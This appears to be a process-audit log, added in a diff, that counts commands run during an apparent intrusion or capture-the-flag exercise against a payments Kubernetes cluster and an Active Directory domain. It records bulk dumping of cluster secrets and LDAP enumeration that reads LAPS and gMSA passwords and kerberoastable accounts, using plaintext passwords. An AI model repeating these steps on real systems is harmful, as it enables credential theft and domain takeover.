@@ -1,0 +1,82 @@
+total with args: 166
+=== distinct exec+args (top 80) ===
+   18 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret -n payments -o 676F2D74656D706C6174653D7B7B72616E6765202C203A3D202E646174617D7D7B7B7D7D3D7B7B7C6261736536346465636F64657D7D7B7B6E7D7D7B7B656E647D7D
+   17 sh :: sh /tmp/pl.sh
+    7 base64 :: base64 -d /tmp/ld.b64
+    6 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get secret -o jsonpath={.data}
+    5 grep :: grep 20202020746F6B656E3A /opt/mizan-deploy/kubeconfig
+    4 wc :: wc -l /tmp/ld.py
+    4 python3 :: python3 /tmp/ld.py 10.10.1.10  (objectClass=*) namingContexts,defaultNamingContext,dnsHostName,domainControllerFunctionality,forestFunctionality,supportedLDAPVersion,serverName,rootDomainNamingContext
+    4 sh :: sh /tmp/d.sh
+    3 partx :: partx --help
+    3 sh :: sh /tmp/u.sh
+    2 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret settlement-ad -n payments -o jsonpath={.data}
+    2 wc :: wc -l /tmp/artx_all.txt
+    2 /usr/local/bin/kubectl :: /usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get secrets -A -o yaml
+    2 /usr/local/bin/kubectl :: /usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get cm -A -o yaml
+    1 stat :: stat -c %a /opt/mizan-deploy/kubeconfig
+    1 cat :: cat /opt/mizan-deploy/kubeconfig
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get ns
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get pods -A
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get pods,deploy,svc,secrets,configmaps
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get secret settlement-ad -o yaml
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get secret mizanpay-db -o yaml
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get secret payout-partners payment-providers merchant-acquiring fx-rates-provider mizanpay-api-keys settlement-bank -o yaml
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments auth can-i --list
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get nodes -o wide
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get pods -A -o wide
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get all -n payments -o wide
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get svc,endpoints -n payments
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n payments -o name
+    1 grep :: grep -iE server|ca-data|token|namespace /opt/mizan-deploy/kubeconfig
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n payments -o json
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret deployer-token -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret fx-rates-provider -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret merchant-acquiring -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret mizanpay-api-keys -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret mizanpay-db -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret payment-providers -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret payout-partners -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret settlement-bank -n payments -o jsonpath={.data}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get deploy mizanpay-api -n payments -o jsonpath={.spec.template.spec.containers[0].env}
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get cm -n payments -o name
+    1 ls :: ls -l /tmp/ld.py
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n default -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n kube-system -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n kyc -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n mizan-core -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n monitoring -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n argocd -o name
+    1 kubectl :: kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secrets -n ingress-nginx -o name
+    1 wc :: wc -c /tmp/ld.b64
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10  (objectClass=*) defaultNamingContext
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10 DC=corp,DC=mizanchain,DC=com (objectClass=*) dc,distinguishedName,objectClass 0
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=svc_settle) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl,servicePrincipalName,lastLogonTimestamp 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=r.cruz) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D446F6D61696E2041646D696E732928636E3D456E74657270726973652041646D696E732928636E3D41646D696E6973747261746F72732928636E3D56504E205573657273292929 cn,member,distinguishedName,description 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(description=*)) sAMAccountName,cn,description,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com (objectClass=*) cn,sAMAccountName,description,memberOf,distinguishedName,userAccountControl,adminCount,servicePrincipalName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=computer) cn,dNSHostName,operatingSystem,description,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) defaultNamingContext 0 MIZAN\helpdesk.temp Spring2026#
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (&(objectClass=user)(!(sAMAccountName=krbtgt))) sAMAccountName,cn,description,userAccountControl,memberOf 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=user) sAMAccountName,description,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) ms-Mcs-AdmPwd,cN 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=WS01$) msLAPS-Password,msLAPS-PasswordExpirationTime 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=provAgentgMSA$) msDS-ManagedPassword,msDS-ManagedPasswordInterval,memberOf,distinguishedName 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=pGMSA_59e1fd0b$) msDS-ManagedPassword,memberOf,distinguishedName,msDS-ManagedPasswordInterval 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (objectClass=group) cn,description,distinguishedName,member 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com 2826286F626A656374436C6173733D67726F757029287C28636E3D49542041646D696E732928636E3D5365727665722041646D696E732928636E3D576F726B73746174696F6E2041646D696E732928636E3D48656C706465736B2928636E3D457865637574697665732928636E3D46696E616E63652928636E3D53514C20526561646572732928636E3D56504E2055736572732928636E3D4852292929 cn,member 2 MIZAN\svc_
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (servicePrincipalName=*) sAMAccountName,servicePrincipalName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (userAccountControl:1.2.840.113556.1.4.803:=4194304) sAMAccountName,userAccountControl 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636 CN=System,DC=corp,DC=mizanchain,DC=com (objectClass=trustedDomain) cn,trustDirection,trustPartner 2 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 python3 :: python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) ms-DS-MachineAccountQuota,domainFunctionality,forestFunctionality,domainControllerFunctionality,isGlobalCatalogReady 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1!
+    1 head :: head -30 /opt/mizan-deploy/kubeconfig
+    1 getent :: getent hosts vps artex artx
+    1 grep :: grep -niE flag|artex|objective|treasure|secret /tmp/artx_all.txt
+    1 grep :: grep -c ##TABLE /tmp/artx_all.txt
+    1 awk :: awk 6C656E6774683C323030202626202F5B46665D5B4C6C5D5B41615D5B47675D2F /tmp/artx_all.txt
+    1 head :: head -40 /tmp/artx_all.txt
+    1 grep :: grep -inE artex|flag\{|VTX|MZN\{|objective /tmp/artx_all.txt
+    1 sh :: sh /tmp/i.sh artx_02b78f3d artx_0338504a artx_3947bced artx_5a67f4ea artx_fd9f89b7
